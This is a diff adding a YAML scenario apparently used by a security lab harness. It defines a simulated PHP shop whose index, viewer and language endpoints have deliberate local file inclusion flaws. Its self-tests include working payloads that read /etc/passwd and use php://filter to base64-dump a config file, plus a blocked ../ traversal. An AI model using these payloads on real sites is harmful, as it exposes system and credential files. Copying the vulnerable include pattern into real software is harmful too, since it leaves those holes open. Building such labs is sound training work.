@@ -1,0 +1,36 @@
+# yaml-language-server: $schema=https://cyphernova1337.github.io/Touchstone/schema/scenario-1.json
+format: 1
+
+id: lfi/php-include
+track: lfi
+title: "PHP pages that include() what you ask for."
+description: >
+  The index includes its page parameter as given, so absolute paths and
+  php://filter both work. The viewer adds .php to the end, which stops
+  /etc/passwd but not php://filter. The language switcher only includes
+  languages that exist.
+seed: 50102
+world:
+  site: {name: Fernhill Supply}
+  zones:
+    - name: shop.test
+      records:
+        - {name: shop, type: A, value: "@shop"}
+  resolvers:
+    - {name: honest, ip: 10.77.0.2}
+  hosts:
+    - name: shop
+      ip: 10.77.0.20
+      role: lfi
+      hostname: shop.shop.test
+      endpoints:
+        - {path: "/index.php", param: "page", value: "pages/home.php", engine: "php", errors: "verbose"}
+        - {path: "/view.php", param: "p", value: "pages/about", engine: "php", suffix: ".php", errors: "verbose"}
+        - {path: "/lang.php", param: "l", value: "en", engine: "php", base: "/var/www/html/lang/", suffix: ".php", filter: "allowlist", errors: "verbose"}
+input:
+  domain: shop.test
+selftest:
+  - {url: "http://shop.shop.test/index.php?page=/etc/passwd", via: "shop", contains: "root:x:0:0"}
+  - {url: "http://shop.shop.test/view.php?p=php://filter/convert.base64-encode/resource=config", via: "shop", contains: "PD9waHAKJGRiX2hvc3QgPSAn"}
+  - {url: "http://shop.shop.test/view.php?p=/etc/passwd", via: "shop", contains: "Failed to open stream"}
+  - {url: "http://shop.shop.test/lang.php?l=../config", via: "shop", status: 404}
